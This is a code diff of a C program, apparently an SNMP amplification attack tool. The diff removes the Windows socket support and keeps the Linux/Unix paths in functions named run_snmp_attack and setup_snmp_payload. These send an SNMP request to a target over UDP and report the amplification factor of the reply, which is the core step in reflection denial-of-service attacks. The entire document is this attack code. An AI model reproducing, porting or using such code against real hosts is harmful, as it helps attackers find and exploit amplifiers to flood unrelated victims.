@@ -5,19 +5,10 @@
 #include <string.h>
 #include <stdio.h>
 #include <stdlib.h>
-
-//Windows headers
-#ifdef _WIN32
-#include <winsock2.h>
-#include <ws2tcpip.h>
-#pragma comment(lib, "ws2_32.lib")
-#else
-// Linux/Unix headers
 #include <unistd.h>
 #include <arpa/inet.h>
 #include <sys/socket.h>
 #include <sys/time.h>
-#endif
 
 int setup_snmp_payload(char* buffer, int max_len) {
     unsigned char snmp_raw[] = {
@@ -42,13 +33,6 @@ int setup_snmp_payload(char* buffer, int max_len) {
 }
 
 int run_snmp_attack(const char* target_ip, int port) {
-#ifdef _WIN32
-    WSADATA wsaData;
-    if (WSAStartup(MAKEWORD(2, 2), &wsaData) != 0) {
-        printf("Winsock initialization failed.\n");
-        return 1;
-    }
-#endif
 
     int sock;
     struct sockaddr_in server_addr;
@@ -71,16 +55,10 @@ int run_snmp_attack(const char* target_ip, int port) {
     printf("[*] Sending to %s:%d...\n", target_ip, port);
     sendto(sock, buffer, payload_len, 0, (const struct sockaddr*)&server_addr, sizeof(server_addr));
 
-    // Set Timeout
-#ifdef _WIN32
-    DWORD timeout = 2000;
-    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, (const char*)&timeout, sizeof(timeout));
-#else
     struct timeval tv;
     tv.tv_sec = 2;
     tv.tv_usec = 0;
     setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, (const char*)&tv, sizeof tv);
-#endif
 
     int addr_len = sizeof(server_addr); 
     int n = recvfrom(sock, recv_buffer, sizeof(recv_buffer), 0, (struct sockaddr*)&server_addr, &addr_len);
@@ -93,13 +71,7 @@ int run_snmp_attack(const char* target_ip, int port) {
         printf("[+] Amplification Factor: %.2fx\n", (float)n / payload_len);
     }
 
-    // Cleanup
-#ifdef _WIN32
-    closesocket(sock);
-    WSACleanup();
-#else
     close(sock);
-#endif
 
     return 0;
 }
